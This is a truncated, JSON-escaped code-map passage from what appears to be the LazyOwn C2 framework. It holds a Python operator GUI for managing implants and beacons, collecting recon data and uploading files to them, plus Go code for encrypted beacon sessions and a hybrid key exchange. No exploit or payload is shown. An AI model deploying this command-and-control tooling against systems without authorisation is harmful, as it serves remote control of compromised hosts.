data['portscan_results']:\n                                    data['portscan_results'][host] = {}\n                                data['portscan_results'][host][port] = status\n\n                # Detectar software útil desde el comando 'softenum'\n                if command == 'softenum:' and 'Useful software:' in output:\n                    software_list = output.split('Useful software: ')[-1]\n                    sw_items = [sw.strip() for sw in software_list.split(',')]\n                    data['useful_software'].update(sw_items)\n\n                # Guardar la última configuración de red\n                if command == 'netconfig:':\n                    data['netconfig'] = output\n\n    except Exception as e:\n        print(f\"Error loading intel data for {client_id}: {e}\")\n\n    # Convertir sets a listas ordenadas para la UI\n    data['discovered_ips'] = sorted(list(data['discovered_ips']))\n    data['useful_software'] = sorted(list(data['useful_software']))\n\n    return data\n\n# === HANDLERS DE ARCHIVOS ===\nclass LogHandler(FileSystemEventHandler):\n    def __init__(self, log_dir):\n        self.log_dir = log_dir\n        self.last_positions = {}\n\n    def on_modified(self, event):\n        if event.is_directory or not event.src_path.endswith(\".log\"):\n            return\n        \n        filename = os.path.basename(event.src_path)\n        if filename.startswith(\"LazyOwn_session\"):\n            return\n\n        client_id = filename.replace('.log', '')\n        self.process_log_file(client_id)\n\n    def process_log_file(self, client_id):\n        log_path = os.path.join(self.log_dir, f\"{client_id}.log\")\n        if not os.path.exists(log_path):\n            return\n\n        last_pos = self.last_positions.get(client_id, 0)\n\n        try:\n            with open(log_path, 'r', encoding='utf-8') as f:\n                f.seek(last_pos)\n                \n                reader = csv.reader(f)\n                for row in reader:\n                    if len(row) \u003e 10:\n                        output = row[10].strip()\n                        command = row[9].strip() if len(row) \u003e 9 else \"N/A\"\n                        # ... (condición para evitar outputs vacíos)\n                        event_queue.put({\n                            'type': 'command_output',\n                            'client_id': client_id,\n                            'command': row[9].strip() if len(row) \u003e 9 else \"N/A\",  # \u003c-- AÑADIR ESTA LÍNEA\n                            'output': output\n                        })\n\n                self.last_positions[client_id] = f.tell()\n\n        except Exception as e:\n            event_queue.put({\n                'type': 'error',\n                'message': f\"Error procesando {log_path}: {e}\"\n            })\n\ndef process_queue():\n    while not event_queue.empty():\n        event = event_queue.get_nowait()\n        \n        if event['type'] == 'command_output':\n            # Mostrar en Event Log\n            show_notification(f\"[{event['client_id']}] \u003c\u003c {event['command']} -\u003e {event['output']}\", \"info\")\n            \n            # Mostrar en pestaña del beacon\n            if event['client_id'] in beacon_tabs:\n                console = beacon_tabs[event['client_id']].console\n                console.add_text(f\"\u003c\u003c {event['output']}\", \"response\")\n        \n        elif event['type'] == 'error':\n            show_notification(f\"[ERROR] {event['message']}\", \"error\")\n    \n    root.after(100, process_queue)\n\ndef start_polling():\n    global polling, event_handler, observer\n    polling = True\n    event_handler = LogHandler(LOG_DIR)\n    observer = Observer()\n    observer.schedule(event_handler, path=LOG_DIR, recursive=False)\n    observer.start()\n    threading.Thread(target=auto_refresh_clients, daemon=True).start()\n\ndef stop_polling():\n    global polling, observer\n    polling = False\n    if observer:\n        observer.stop()\n        observer.join()\n\ndef auto_refresh_clients():\n    while polling:\n        time.sleep(60)  # Refresh cada 10 segundos\n        if root.winfo_exists():\n            root.after(0, refresh_clients)\n        else:\n            break\n\n# === FUNCIONES DE CARGA DE DATOS ===\ndef load_implants_data():\n    implants = []\n    try:\n        for file in os.listdir(SESSIONS_DIR):\n            if file.startswith(\"implant_config_\") and file.endswith(\".json\"):\n                with open(os.path.join(SESSIONS_DIR, file), 'r') as f:\n                    data = json.load(f)\n                    implants.append(data)\n    except Exception as e:\n        show_notification(f\"Error cargando implantes: {e}\", \"error\")\n    return implants\n\ndef load_banners_data():\n    try:\n        with open(os.path.join(SESSIONS_DIR, \"banners.json\"), 'r') as f:\n            return json.load(f)\n    except Exception as e:\n        show_notification(f\"Error cargando banners: {e}\", \"error\")\n        return []\n\ndef load_access_log():\n    entries = []\n    log_path = os.path.join(SESSIONS_DIR, \"access.log\")\n    try:\n        if os.path.exists(log_path):\n            with open(log_path, 'r') as f:\n                for line in f:\n                    match = re.match(r\"(\\d{4}-\\d{2}-\\d{2} \\d{2}:\\d{2}:\\d{2},\\d{3}) - (\\w+) - (.+)\", line)\n                    if match:\n                        entries.append({\n                            'timestamp': match.group(1),\n                            'level': match.group(2),\n                            'message': match.group(3)\n                        })\n    except Exception as e:\n        show_notification(f\"Error cargando access log: {e}\", \"error\")\n    return entries\n\ndef upload_file():\n    file_path = filedialog.askopenfilename()\n    if not file_path or not current_beacon:\n        show_notification(\"Selecciona un archivo y un beacon\", \"warning\")\n        return\n    \n    try:\n        with open(file_path, 'rb') as f:\n            files = {'file': f}\n            data = {'client_id': current_beacon}\n            resp = requests.post(f\"{API_BASE}/upload\", files=files, data=data, verify=False)\n            \n            if resp.status_code == 200:\n                show_notification(f\"✓ Archivo {os.path.basename(file_path)} subido a {current_beacon}\", \"success\")\n            else:\n                show_notification(f\"✗ Error subiendo archivo: {resp.status_code}\", \"error\")\n                \n    except Exception as e:\n        show_notification(f\"✗ Error subiendo archivo: {str(e)}\", \"error\")\n\n# === INTERFAZ PRINCIPAL MEJORADA ===\ndef create_modern_ui():\n    global root, console_notebook, events_text, status_bar, implants_container, beacon_tabs\n    global implants_frame, toggle_view_btn, main_container  # \u003c- AGREGADO\n\n\n    root = tk.Tk()\n    root.title(\"LazyOwn C2 - Modern Interface\")\n    root.geometry(\"1600x1000\")\n    root.configure(bg=COLORS['bg_primary'])\n    root.minsize(1200, 800)\n\n    # Configurar tema moderno\n    setup_modern_theme()\n\n    # === BARRA DE ESTADO ===\n    status_bar = StatusBar(root)\n\n    # === CONTENEDOR PRINCIPAL CON SCROLL VERTICAL ===\n    main_canvas = tk.Canvas(root, bg=COLORS['bg_primary'], highlightthickness=0)\n    main_scrollbar = ttk.Scrollbar(root, orient=\"vertical\", command=main_canvas.yview)\n    main_container = ttk.Frame(main_canvas, style=\"Modern.TFrame\")\n\n    main_container.bind(\n        \"\u003cConfigure\u003e\",\n        lambda e: main_canvas.configure(scrollregion=main_canvas.bbox(\"all\"))\n    )\n\n    def configure_canvas_width(event):\n        main_canvas.itemconfig(canvas_window, width=event.width)\n\n    canvas_window = main_canvas.create_window((0, 0), window=main_container, anchor=\"nw\")\n    main_canvas.bind(\"\u003cConfigure\u003e\", configure_canvas_width)\n    main_canvas.configure(yscrollcommand=main_scrollbar.set)\n\n    main_canvas.pack(side=\"left\", fill=\"both\", expand=True)\n    main_scrollbar.pack(side=\"right\", fill=\"y\")\n    # Scroll con el mouse\n    main_canvas.bind_all(\"\u003cMouseWheel\u003e\", lambda e: main_canvas.yview_scroll(int(-1*(e.delta/120)), \"units\"))    \n    # === HEADER SUPERIOR (título + botón) ===\n    header_frame = ttk.Frame(main_container, style=\"Modern.TFrame\")\n    header_frame.pack(fill=tk.X, pady=(0, 5))\n\n    title_label = ttk.Label(header_frame, text=\"🎯 Implantes Activos\", style=\"Title.TLabel\")\n    title_label.pack(side=tk.LEFT)\n\n    toggle_view_btn = ttk.Button(header_frame, text=\"📋 Vista Tabla\",\n                            style=\"Modern.TButton\",\n                            command=toggle_global_view)\n    toggle_view_btn.pack(side=tk.RIGHT, padx=(0, 10))\n    # Contenedor fijo para implantes (siempre arriba)\n    implants_frame = ttk.Frame(main_container, style=\"Card.TFrame\")\n    implants_frame.pack(side=tk.TOP, fill=tk.BOTH, expand=False, pady=(0, 10))\n\n    # Contenedor fijo para la consola (siempre abajo)\n    console_frame = ttk.Frame(main_container, style=\"Modern.TFrame\")\n    console_frame.pack(side=tk.BOTTOM, fill=tk.BOTH, expand=True)\n    # Botón para alternar vista global\n    toggle_view_btn = ttk.Button(implants_frame, text=\"📋 Vista Tabla\",\n                                style=\"Modern.TButton\",\n                                command=toggle_global_view)\n    toggle_view_btn.pack(side=tk.RIGHT, padx=(0, 10))\n    # Scrollable frame para implantes\n    canvas_frame = ttk.Frame(implants_frame, style=\"Modern.TFrame\")\n    canvas_frame.pack(fill=tk.X, padx=10, pady=10)\n\n    implants_canvas = tk.Canvas(canvas_frame, bg=COLORS['bg_primary'], \n                               highlightthickness=0, height=300)\n    implants_scrollbar = ttk.Scrollbar(canvas_frame, orient=\"horizontal\", \n                                      command=implants_canvas.xview)\n    implants_canvas.configure(xscrollcommand=implants_scrollbar.set)\n\n    implants_container = ttk.Frame(implants_canvas, style=\"Modern.TFrame\")\n    implants_canvas.create_window((0, 0), window=implants_container, anchor=\"nw\")\n\n    implants_canvas.pack(fill=tk.BOTH, expand=True)\n    implants_scrollbar.pack(fill=tk.X, pady=(5, 0))\n\n    def configure_scroll_region(event):\n        implants_canvas.configure(scrollregion=implants_canvas.bbox(\"all\"))\n\n    implants_container.bind(\"\u003cConfigure\u003e\", configure_scroll_region)\n\n    # === PANEL PRINCIPAL - NOTEBOOK ===\n    main_notebook = ttk.Notebook(main_container, style=\"Modern.TNotebook\")\n    main_notebook.pack(fill=tk.BOTH, expand=True)\n\n    # --- Pestaña: Consolas ---\n    console_frame = ttk.Frame(main_notebook, style=\"Modern.TFrame\")\n    main_notebook.add(console_frame, text=\"💻 Consolas\")\n\n    console_notebook = ttk.Notebook(console_frame, style=\"Modern.TNotebook\")\n    console_notebook.pack(fill=tk.BOTH, expand=True, padx=5, pady=5)\n\n    # Event Log como primera pestaña\n    event_frame = ttk.Frame(console_notebook, style=\"Modern.TFrame\")\n    console_notebook.add(event_frame, text=\"📋 Event Log\")\n    \n    events_console = ModernConsole(event_frame, \"GLOBAL\")\n    events_console.pack(fill=tk.BOTH, expand=True)\n    events_text = events_console.output\n\n    # --- Pestaña: Datos ---\n    data_frame = ttk.Frame(main_notebook, style=\"Modern.TFrame\")\n    main_notebook.add(data_frame, text=\"📊 Datos\")\n\n    data_notebook = ttk.Notebook(data_frame, style=\"Modern.TNotebook\")\n    data_notebook.pack(fill=tk.BOTH, expand=True, padx=5, pady=5)\n\n    # Subpestaña: Banners\n    banner_tree = ModernTreeview(data_notebook, \n                                (\"hostname\", \"port\", \"protocol\", \"service\", \"extra\"),\n                                load_banners_data)\n    banner_tree.set_title(\"🌐 Banner Grabbing\")\n    data_notebook.add(banner_tree, text=\"Banners\")\n\n    # Subpestaña: Implantes\n    implant_tree = ModernTreeview(data_notebook,\n                                 (\"name\", \"os\", \"rhost\", \"sleep\", \"created\"),\n                                 load_implants_data)\n    implant_tree.set_title(\"🔧 Configuración de Implantes\")\n    data_notebook.add(implant_tree, text=\"Implantes\")\n\n    # Subpestaña: Access Log\n    access_tree = ModernTreeview(data_notebook,\n                                (\"timestamp\", \"level\", \"message\"),\n                                load_access_log)\n    access_tree.set_title(\"📝 Registro de Accesos\")\n    data_notebook.add(access_tree, text=\"Access Log\")\n\n    # --- Pestaña: Herramientas ---\n    tools_frame = ttk.Frame(main_notebook, style=\"Modern.TFrame\")\n    main_notebook.add(tools_frame, text=\"🛠️ Herramientas\")\n\n    tools_container = ttk.Frame(tools_frame, style=\"Modern.TFrame\")\n    tools_container.pack(fill=tk.BOTH, expand=True, padx=10, pady=10)\n\n    # Grid de herramientas\n    create_tools_grid(tools_container)\n\n    # === MENÚ MEJORADO ===\n    create_modern_menu()\n\n    # === ATAJOS DE TECLADO ===\n    setup_keyboard_shortcuts()\n\n    # === INICIALIZACIÓN ===\n    beacon_tabs = {}\n    \n    # Mostrar mensaje de bienvenida\n    show_notification(\"🚀 LazyOwn C2 iniciado - Presiona Ctrl+L para conectar\", \"info\")\n    \n    # Intentar conexión automática\n    root.after(1000, login)\n    \n    # Iniciar procesamiento de eventos\n    root.after(100, process_queue)\n    \n    # Configurar cierre\n    root.protocol(\"WM_DELETE_WINDOW\", on_closing)\n    \n    return root\n\ndef create_tools_grid(parent):\n    \"\"\"Crear grid de herramientas\"\"\"\n    \n    # Herramientas principales\n    tools = [\n        {\n            \"name\": \"📁 Subir Archivo\",\n            \"desc\": \"Subir archivo al beacon seleccionado\",\n            \"command\": upload_file,\n            \"style\": \"Primary.TButton\"\n        },\n        {\n            \"name\": \"🔄 Actualizar\",\n            \"desc\": \"Actualizar lista de beacons\",\n            \"command\": refresh_clients,\n            \"style\": \"Success.TButton\"\n        },\n        {\n            \"name\": \"🔌 Reconectar\",\n            \"desc\": \"Reconectar al servidor C2\",\n            \"command\": login,\n            \"style\": \"Modern.TButton\"\n        },\n        {\n            \"name\": \"💾 Exportar Logs\",\n            \"desc\": \"Exportar logs de sesión\",\n            \"command\": export_logs,\n            \"style\": \"Modern.TButton\"\n        },\n        {\n            \"name\": \"🗂️ Gestionar Payloads\",\n            \"desc\": \"Generar y gestionar payloads\",\n            \"command\": manage_payloads,\n            \"style\": \"Modern.TButton\"\n        },\n        {\n            \"name\": \"📊 Estadísticas\",\n            \"desc\": \"Ver estadísticas del C2\",\n            \"command\": show_statistics,\n            \"style\": \"Modern.TButton\"\n        }\n    ]\n    \n    # Crear cards para cada herramienta\n    for i, tool in enumerate(tools):\n        card = create_tool_card(parent, tool)\n        card.grid(row=i//3, column=i%3, padx=10, pady=10, sticky=\"ew\")\n    \n    # Configurar columnas\n    for i in range(3):\n        parent.columnconfigure(i, weight=1)\n\ndef create_tool_card(parent, tool):\n    \"\"\"Crear card de herramienta\"\"\"\n    card = ttk.Frame(parent, style=\"Card.TFrame\")\n    \n    content = ttk.Frame(card, style=\"Modern.TFrame\")\n    content.pack(fill=tk.BOTH, expand=True, padx=15, pady=15)\n    \n    # Título\n    title_label = ttk.Label(content, text=tool[\"name\"], \n     ", "src_lines": 1829, "src_cut": 1, "src_why": "", "syms": [{"n": "setup_modern_theme", "k": "function", "l": 73, "s": "def setup_modern_theme()", "d": ""}, {"n": "StatusBar", "k": "class", "l": 172, "s": "class StatusBar(Frame)", "d": ""}, {"n": "__init__", "k": "method", "l": 173, "s": "def __init__(self, parent)", "d": ""}, {"n": "update_status", "k": "method", "l": 188, "s": "def update_status(self, text, connected)", "d": ""}, {"n": "update_time", "k": "method", "l": 194, "s": "def update_time(self)", "d": ""}, {"n": "ModernTreeview", "k": "class", "l": 199, "s": "class ModernTreeview(Frame)", "d": ""}, {"n": "__init__", "k": "method", "l": 200, "s": "def __init__(self, parent, columns, data_loader)", "d": ""}, {"n": "refresh_data", "k": "method", "l": 241, "s": "def refresh_data(self)", "d": ""}, {"n": "set_title", "k": "method", "l": 253, "s": "def set_title(self, title)", "d": ""}, {"n": "ModernConsole", "k": "class", "l": 256, "s": "class ModernConsole(Frame)", "d": ""}, {"n": "__init__", "k": "method", "l": 257, "s": "def __init__(self, parent, client_id)", "d": ""}, {"n": "load_command_history", "k": "method", "l": 310, "s": "def load_command_history(self)", "d": "Carga el historial de comandos desde el archivo .log del cliente"}, {"n": "send_command", "k": "method", "l": 333, "s": "def send_command(self, client_id)", "d": ""}, {"n": "navigate_history_up", "k": "method", "l": 358, "s": "def navigate_history_up(self, event)", "d": "Navegar hacia arriba en el historial de comandos"}, {"n": "navigate_history_down", "k": "method", "l": 372, "s": "def navigate_history_down(self, event)", "d": "Navegar hacia abajo en el historial de comandos"}, {"n": "add_text", "k": "method", "l": 387, "s": "def add_text(self, text, tag)", "d": ""}, {"n": "ImplantCard", "k": "class", "l": 391, "s": "class ImplantCard(Frame)", "d": ""}, {"n": "__init__", "k": "method", "l": 392, "s": "def __init__(self, parent, client_id, on_select)", "d": ""}, {"n": "load_latest_client_info", "k": "method", "l": 489, "s": "def load_latest_client_info(self)", "d": "Carga la información más reciente del cliente desde su archivo .log Y su archivo .json de configuración."}, {"n": "update_status_indicator", "k": "method", "l": 539, "s": "def update_status_indicator(self)", "d": "Actualiza el indicador de estado basado en la última actividad"}, {"n": "on_card_click", "k": "method", "l": 554, "s": "def on_card_click(self, event)", "d": ""}, {"n": "open_console", "k": "method", "l": 558, "s": "def open_console(self)", "d": ""}, {"n": "open_files", "k": "method", "l": 562, "s": "def open_files(self)", "d": ""}, {"n": "open_processes", "k": "method", "l": 566, "s": "def open_processes(self)", "d": ""}, {"n": "load_os_image", "k": "method", "l": 570, "s": "def load_os_image(self, client_id)", "d": "Cargar imagen del sistema operativo basado en el client_id"}, {"n": "toggle_view", "k": "method", "l": 601, "s": "def toggle_view(self)", "d": ""}, {"n": "show_table_view", "k": "method", "l": 611, "s": "def show_table_view(self)", "d": ""}, {"n": "show_card_view", "k": "method", "l": 656, "s": "def show_card_view(self)", "d": ""}, {"n": "login", "k": "function", "l": 662, "s": "def login()", "d": ""}, {"n": "show_notification", "k": "function", "l": 683, "s": "def show_notification(message, type)", "d": "Mostrar notificación en el sistema"}, {"n": "refresh_clients", "k": "function", "l": 699, "s": "def refresh_clients()", "d": ""}, {"n": "select_client", "k": "function", "l": 718, "s": "def select_client(client_id)", "d": ""}, {"n": "create_beacon_tab", "k": "function", "l": 729, "s": "def create_beacon_tab(client_id)", "d": "Crea una nueva pestaña para un beacon, con subpestañas de Consola e Intel."}, {"n": "load_implant_config", "k": "function", "l": 756, "s": "def load_implant_config(client_id)", "d": "Carga la configuración del implant desde el archivo JSON."}, {"n": "create_intel_tab", "k": "function", "l": 769, "s": "def create_intel_tab(parent, client_id)", "d": "Crea la pestaña de Inteligencia/Recon para un beacon específico."}, {"n": "create_section_header", "k": "function", "l": 850, "s": "def create_section_header(parent, title)", "d": "Crea un encabezado de sección para la pestaña de Intel."}, {"n": "load_intel_data", "k": "function", "l": 857, "s": "def load_intel_data(client_id)", "d": "Extrae y parsea datos de inteligencia del archivo .log del cliente."}, {"n": "is_client_active", "k": "function", "l": 922, "s": "def is_client_active(client_id)", "d": ""}, {"n": "load_latest_client_info_dict", "k": "function", "l": 928, "s": "def load_latest_client_info_dict(client_id)", "d": ""}, {"n": "refresh_table_view", "k": "function", "l": 963, "s": "def refresh_table_view(tree)", "d": ""}]}, {"id": "file:beacon_sessions.go", "f": "beacon_sessions.go", "l": "beacon_sessions.go", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "go", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": 1.1606, "p": [-0.97699, -0.125, -0.17282], "src": "package main\n\nimport (\n\t\"crypto/rand\"\n\t\"encoding/base64\"\n\t\"encoding/binary\"\n\t\"errors\"\n\t\"sync\"\n\t\"time\"\n)\n\nconst (\n\tbeaconSessionTTL     = 300 * time.Second\n\tbeaconMaxSessions    = 4096\n\tbeaconReplaySize     = 1024\n\tbeaconSessionIDBytes = 32\n)\n\nvar ErrBeaconSession = errors.New(\"unknown or expired beacon session\")\n\ntype beaconSession struct {\n\tkeys     *BeaconSessionKeys\n\texpires  time.Time\n\toutCount uint64\n\treplay   *BeaconReplayWindow\n\tclientID string\n}\n\ntype BeaconSessionStore struct {\n\tmu       sync.Mutex\n\tsessions map[string]*beaconSession\n}\n\nfunc NewBeaconSessionStore() *BeaconSessionStore {\n\treturn &BeaconSessionStore{sessions: map[string]*beaconSession{}}\n}\n\nfunc (s *BeaconSessionStore) sweep(now time.Time) {\n\tfor id, entry := range s.sessions {\n\t\tif !entry.expires.After(now) {\n\t\t\tdelete(s.sessions, id)\n\t\t}\n\t}\n}\n\nfunc (s *BeaconSessionStore) Create(keys *BeaconSessionKeys, clientID string) string {\n\traw := make([]byte, beaconSessionIDBytes)\n\tif _, err := rand.Read(raw); err != nil {\n\t\treturn \"\"\n\t}\n\tsessionID := base64.RawURLEncoding.EncodeToString(raw)\n\tnow := time.Now()\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\ts.sweep(now)\n\tif len(s.sessions) \u003e= beaconMaxSessions {\n\t\toldest := \"\"\n\t\tvar oldestExpiry time.Time\n\t\tfor id, entry := range s.sessions {\n\t\t\tif oldest == \"\" || entry.expires.Before(oldestExpiry) {\n\t\t\t\toldest, oldestExpiry = id, entry.expires\n\t\t\t}\n\t\t}\n\t\tdelete(s.sessions, oldest)\n\t}\n\ts.sessions[sessionID] = &beaconSession{\n\t\tkeys:     keys,\n\t\texpires:  now.Add(beaconSessionTTL),\n\t\toutCount: 1,\n\t\treplay:   NewBeaconReplayWindow(beaconReplaySize),\n\t\tclientID: clientID,\n\t}\n\treturn sessionID\n}\n\nfunc (s *BeaconSessionStore) getLocked(sessionID string) *beaconSession {\n\tentry := s.sessions[sessionID]\n\tif entry == nil {\n\t\treturn nil\n\t}\n\tif !entry.expires.After(time.Now()) {\n\t\tdelete(s.sessions, sessionID)\n\t\treturn nil\n\t}\n\treturn entry\n}\n\nfunc (s *BeaconSessionStore) get(sessionID string) *beaconSession {\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\treturn s.getLocked(sessionID)\n}\n\nfunc (s *BeaconSessionStore) Keys(sessionID string) *BeaconSessionKeys {\n\tentry := s.get(sessionID)\n\tif entry == nil {\n\t\treturn nil\n\t}\n\treturn entry.keys\n}\n\nfunc (s *BeaconSessionStore) BindClient(sessionID, clientID string) bool {\n\tif clientID == \"\" {\n\t\treturn false\n\t}\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\tentry := s.getLocked(sessionID)\n\tif entry == nil {\n\t\treturn false\n\t}\n\tif entry.clientID != \"\" && entry.clientID != clientID {\n\t\treturn false\n\t}\n\tentry.clientID = clientID\n\treturn true\n}\n\nfunc (s *BeaconSessionStore) SealToBeacon(sessionID string, plaintext []byte) ([]byte, error) {\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\tentry := s.getLocked(sessionID)\n\tif entry == nil {\n\t\treturn nil, ErrBeaconSession\n\t}\n\tentry.outCount++\n\treturn BeaconSealFrame(entry.keys, beaconDirectionC2B, entry.outCount, plaintext, nil)\n}\n\nfunc (s *BeaconSessionStore) OpenFromBeacon(sessionID string, frame []byte) ([]byte, error) {\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\tentry := s.getLocked(sessionID)\n\tif entry == nil {\n\t\treturn nil, ErrBeaconSession\n\t}\n\treturn BeaconOpenFrame(entry.keys, beaconDirectionB2C, frame, nil, entry.replay)\n}\n\nfunc (s *BeaconSessionStore) Drop(sessionID string) {\n\ts.mu.Lock()\n\tdefer s.mu.Unlock()\n\tdelete(s.sessions, sessionID)\n}\n\nfunc EncodeHandshakeResponse(reply []byte, sessionID string) map[string]any {\n\treturn map[string]any{\n\t\t\"protocol\":   BeaconProtocolID,\n\t\t\"session_id\": sessionID,\n\t\t\"reply\":      string(reply),\n\t\t\"reply_b64\":  base64.StdEncoding.EncodeToString(reply),\n\t}\n}\n\nfunc BeaconNewCounter() (uint64, error) {\n\tvar raw [8]byte\n\tif _, err := rand.Read(raw[:]); err != nil {\n\t\treturn 0, err\n\t}\n\treturn binary.BigEndian.Uint64(raw[:])&((1\u003c\u003c62)-1) + 1, nil\n}", "src_lines": 161, "src_cut": 0, "src_why": "", "syms": [{"n": "beaconSession", "k": "struct", "l": 21, "s": "", "d": ""}, {"n": "BeaconSessionStore", "k": "struct", "l": 29, "s": "", "d": ""}, {"n": "NewBeaconSessionStore", "k": "function", "l": 34, "s": "func NewBeaconSessionStore(", "d": ""}, {"n": "sweep", "k": "function", "l": 38, "s": "func (s *BeaconSessionStore) sweep(", "d": ""}, {"n": "Create", "k": "function", "l": 46, "s": "func (s *BeaconSessionStore) Create(", "d": ""}, {"n": "getLocked", "k": "function", "l": 76, "s": "func (s *BeaconSessionStore) getLocked(", "d": ""}, {"n": "get", "k": "function", "l": 88, "s": "func (s *BeaconSessionStore) get(", "d": ""}, {"n": "Keys", "k": "function", "l": 94, "s": "func (s *BeaconSessionStore) Keys(", "d": ""}, {"n": "BindClient", "k": "function", "l": 102, "s": "func (s *BeaconSessionStore) BindClient(", "d": ""}, {"n": "SealToBeacon", "k": "function", "l": 119, "s": "func (s *BeaconSessionStore) SealToBeacon(", "d": ""}, {"n": "OpenFromBeacon", "k": "function", "l": 130, "s": "func (s *BeaconSessionStore) OpenFromBeacon(", "d": ""}, {"n": "Drop", "k": "function", "l": 140, "s": "func (s *BeaconSessionStore) Drop(", "d": ""}, {"n": "EncodeHandshakeResponse", "k": "function", "l": 146, "s": "func EncodeHandshakeResponse(", "d": ""}, {"n": "BeaconNewCounter", "k": "function", "l": 155, "s": "func BeaconNewCounter(", "d": ""}]}, {"id": "file:crypto.go", "f": "crypto.go", "l": "crypto.go", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "go", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": 2.72139, "p": [-0.22314, -0.875, -0.42963], "src": "package main\n\nimport (\n\t\"crypto/aes\"\n\t\"crypto/cipher\"\n\t\"crypto/ecdh\"\n\t\"crypto/hkdf\"\n\t\"crypto/mlkem\"\n\t\"crypto/rand\"\n\t\"crypto/sha256\"\n\t\"encoding/base64\"\n\t\"encoding/binary\"\n\t\"encoding/json\"\n\t\"errors\"\n\t\"fmt\"\n)\n\nconst (\n\tBeaconProtocolID      = \"lazybeacon/2\"\n\tBeaconProtocolKEM     = \"X25519+ML-KEM-768\"\n\tbeaconProtocolMagic   = \"LZB2\"\n\tbeaconProtocolVer     = byte(2)\n\tbeaconDirectionB2C    = byte(0)\n\tbeaconDirectionC2B    = byte(1)\n\tbeaconFrameHeaderLen  = 14\n\tbeaconMaxFrameBytes   = 16 * 1024 * 1024\n\tbeaconMaxCounter      = uint64(1\u003c\u003c63) - 1\n\tbeaconMaxHandshakeLen = 8192\n)\n\nvar (\n\tErrInvalidFrame      = errors.New(\"invalid lazybeacon/2 frame\")\n\tErrHandshakeMismatch = errors.New(\"lazybeacon/2 handshake protocol mismatch\")\n)\n\ntype beaconHandshakeMessage struct {\n\tProtocol string `json:\"protocol\"`\n\tKEM      string `json:\"kem\"`\n\tX25519   []byte `json:\"x25519\"`\n\tMLKEM768 []byte `json:\"mlkem768\"`\n}\n\ntype BeaconSessionKeys struct {\n\tBeaconToC2     []byte\n\tC2ToBeacon     []byte\n\tTranscriptHash []byte\n}\n\ntype BeaconHybridResponder struct{}\n\nfunc base64DecodeStrict(text string) ([]byte, error) {\n\tif len(text) \u003e beaconMaxHandshakeLen*2 {\n\t\treturn nil, ErrHandshakeMismatch\n\t}\n\treturn base64.StdEncoding.DecodeString(text)\n}\n\nfunc (r *BeaconHybridResponder) Respond(hello []byte) ([]byte, *BeaconSessionKeys, error) {\n\tif len(hello) == 0 || len(hello) \u003e beaconMaxHandshakeLen {\n\t\treturn nil, nil, ErrHandshakeMismatch\n\t}\n\traw := hello\n\ttext := string(hello)\n\tif len(text) \u003e 0 && text[0] != '{' {\n\t\tdecoded, err := base64DecodeStrict(text)\n\t\tif err == nil {\n\t\t\traw = decoded\n\t\t}\n\t}\n\tvar msg beaconHandshakeMessage\n\tif err := json.Unmarshal(raw, &msg); err != nil {\n\t\treturn nil, nil, fmt.Errorf(\"malformed handshake hello: %w\", err)\n\t}\n\tif msg.Protocol != BeaconProtocolID || msg.KEM != BeaconProtocolKEM {\n\t\treturn nil, nil, ErrHandshakeMismatch\n\t}\n\tif len(msg.X25519) != 32 || len(msg.MLKEM768) != 1184 {\n\t\treturn nil, nil, ErrHandshakeMismatch\n\t}\n\tclientPub, err := ecdh.X25519().NewPublicKey(msg.X25519)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\tserverPriv, err := ecdh.X25519().GenerateKey(rand.Reader)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\tsharedX, err := serverPriv.ECDH(clientPub)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\tclientMLKEM, err := mlkem.NewEncapsulationKey768(msg.MLKEM768)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\tsharedM, ciphertext := clientMLKEM.Encapsulate()\n\treplyMsg := beaconHandshakeMessage{\n\t\tProtocol: BeaconProtocolID,\n\t\tKEM:      BeaconProtocolKEM,\n\t\tX25519:   serverPriv.PublicKey().Bytes(),\n\t\tMLKEM768: ciphertext,\n\t}\n\treply, err := json.Marshal(replyMsg)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\tkeys, err := deriveBeaconSessionKeys(sharedX, sharedM, raw, reply)\n\tif err != nil {\n\t\treturn nil, nil, err\n\t}\n\treturn reply, keys, nil\n}\n\nfunc deriveBeaconSessionKeys(sharedX, sharedM, hello, reply []byte) (*BeaconSessionKeys, error) {\n\tif len(sharedX) != 32 || len(sharedM) != 32 {\n\t\treturn nil, errors.New(\"hybrid KEM produced an invalid shared secret length\")\n\t}\n\th := sha256.New()\n\th.Write([]byte(\"lazybeacon/2 hello\\x00\"))\n\th.Write(hello)\n\th.Write([]byte(\"\\x00lazybeacon/2 reply\\x00\"))\n\th.Write(reply)\n\ttranscriptHash := h.Sum(nil)\n\ttranscript := append(append([]byte{}, hello...), reply...)\n\tsecret := append(append([]byte{}, sharedX...), sharedM...)\n\tinfo := append([]byte(\"lazybeacon/2 session keys\\x00\"), transcript...)\n\tmaterial, err := hkdf.Key(sha256.New, secret, transcriptHash, string(info), 64)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\treturn &BeaconSessionKeys{\n\t\tBeaconToC2:     material[:32],\n\t\tC2ToBeacon:     material[32:],\n\t\tTranscriptHash: transcriptHash,\n\t}, nil\n}\n\nfunc (k *BeaconSessionKeys) keyFor(direction byte) ([]byte, error) {\n\tif k == nil {\n\t\treturn nil, errors.New(\"session keys are nil\")\n\t}\n\tswitch direction {\n\tcase beaconDirectionB2C:\n\t\treturn k.BeaconToC2, nil\n\tcase beaconDirectionC2B:\n\t\treturn k.C2ToBeacon, nil\n\tdefault:\n\t\treturn nil, fmt.Errorf(\"unknown direction: %d\", direction)\n\t}\n}\n\nfunc BeaconSealFrame(keys *BeaconSessionKeys, direction byte, counter uint64, plaintext, aad []byte) ([]byte, error) {\n\tif counter \u003e beaconMaxCounter || len(plaintext) \u003e beaconMaxFrameBytes {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tkey, err := keys.keyFor(direction)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\tblock, err := 